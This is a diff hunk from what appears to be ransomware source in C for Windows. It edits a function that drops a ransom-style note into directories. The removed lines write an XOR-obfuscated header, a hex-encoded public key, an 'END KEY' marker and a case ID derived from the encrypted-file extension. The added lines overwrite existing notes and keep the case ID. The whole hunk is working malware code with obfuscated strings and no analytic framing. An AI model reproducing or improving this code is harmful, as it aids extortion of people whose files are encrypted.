@@ -493,17 +493,10 @@ void _drop_note(LPCWSTR dir) {
     if (lstrlenW(dir) > 4000) return;
     lstrcpyW(p, dir);
     lstrcatW(p, L"\\"); lstrcatW(p, _nf());
-    HANDLE h = CreateFileW(p, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_NEW, 0, 0);
+    HANDLE h = CreateFileW(p, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_ALWAYS, 0, 0);
     if (h != INVALID_HANDLE_VALUE) {
         const char* nt = _note(); WriteFile(h, nt, lstrlenA(nt), &dwO, 0);
-        static const unsigned char hdb[] = {156,148,166,178,232,255,242,193,212,38,67,114,100,108,6,0,36,78,48,205,204,130,135,212,172,174,202,208,208,39,58,9,28,51,65}; CHAR hd[64]; for (int hi = 0; hi < sizeof(hdb); hi++) hd[hi] = (CHAR)(hdb[hi] ^ (unsigned char)(0x91 + hi * 13)); hd[sizeof(hdb)] = 0;
-        WriteFile(h, hd, lstrlenA(hd), &dwO, 0);
-        CHAR hx[128]; int n = 0;
-        for (int i = 0; i < 32; i++) { BYTE v = m_publ[i]; hx[n++] = "0123456789abcdef"[v >> 4]; hx[n++] = "0123456789abcdef"[v & 15]; if ((i + 1) % 16 == 0) hx[n++] = (char)10; }
-        WriteFile(h, hx, (DWORD)n, &dwO, 0);
-        const char* ft = "\r\n----- END KEY -----\r\n";
-        WriteFile(h, ft, lstrlenA(ft), &dwO, 0);
-        { const char* ci = "\r\nCase ID: "; WriteFile(h, ci, lstrlenA(ci), &dwO, 0); WCHAR* tp = _ext() + lstrlenW(g_ext) - 8; CHAR ta[9]; for (int i = 0; i < 8; i++) ta[i] = (CHAR)tp[i]; ta[8] = 0; WriteFile(h, ta, 8, &dwO, 0); const char* cn = "\r\n"; WriteFile(h, cn, 1, &dwO, 0); }
+        { const char* ci = "  "; WriteFile(h, ci, lstrlenA(ci), &dwO, 0); WCHAR* tp = _ext() + lstrlenW(g_ext) - 8; CHAR ta[9]; for (int i = 0; i < 8; i++) ta[i] = (CHAR)tp[i]; ta[8] = 0; WriteFile(h, ta, 8, &dwO, 0); const char* cn = "\r\n"; WriteFile(h, cn, 1, &dwO, 0); }
         CloseHandle(h);
     }
 }
